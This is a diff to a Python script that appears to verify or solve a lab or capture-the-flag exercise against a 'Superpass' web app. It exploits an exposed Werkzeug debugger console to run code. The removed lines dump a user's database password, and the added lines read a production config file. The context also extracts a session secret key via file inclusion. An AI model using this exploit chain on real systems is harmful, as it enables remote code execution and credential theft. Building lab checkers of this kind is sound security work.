@@ -337,27 +337,23 @@ def main():
     db_user = unquote(db_uri.username or "")
     db_password = unquote(db_uri.password or "")
     db_name = db_uri.path.lstrip("/")
-    db_code = (
-        "import pymysql\n"
-        f"conn = pymysql.connect(host='127.0.0.1', port={db_uri.port or 3306}, "
-        f"user={db_user!r}, password={db_password!r}, database={db_name!r})\n"
-        "cur = conn.cursor()\n"
-        "cur.execute(\"SELECT password FROM passwords WHERE username='corum' ORDER BY id LIMIT 1\")\n"
-        "print(cur.fetchone()[0])\n"
-        "conn.close()"
-    )
-    debugger_db_result = session.get(
+    debugger_config_result = session.get(
         http_root + "/console",
         headers=superpass_headers,
-        params={"__debugger__": "yes", "cmd": db_code, "frm": "0", "s": debugger_secret},
+        params={
+            "__debugger__": "yes",
+            "cmd": "print(open('/app/config_prod.json').read())",
+            "frm": "0",
+            "s": debugger_secret,
+        },
         timeout=12,
     )
-    assert debugger_db_result.status_code == 200
-    debugger_corum_match = re.search(r"[0-9a-f]{20}", debugger_db_result.text)
-    assert debugger_corum_match, (
-        f"Werkzeug console could not recover the corum DB credential: {debugger_db_result.text[:2000]}"
+    assert debugger_config_result.status_code == 200
+    config = json.loads(read_superpass_file("/app/config_prod.json"))
+    assert config["SQL_URI"] in debugger_config_result.text, (
+        "Werkzeug console could not read the public application's database configuration"
     )
-    debugger_corum_password = debugger_corum_match.group(0)
+
 
     secret_match = re.search(r'SECRET_KEY\s*=\s*"([^"]+)"', lfi.text)
     assert secret_match, "Superpass application source did not disclose its configured session key"
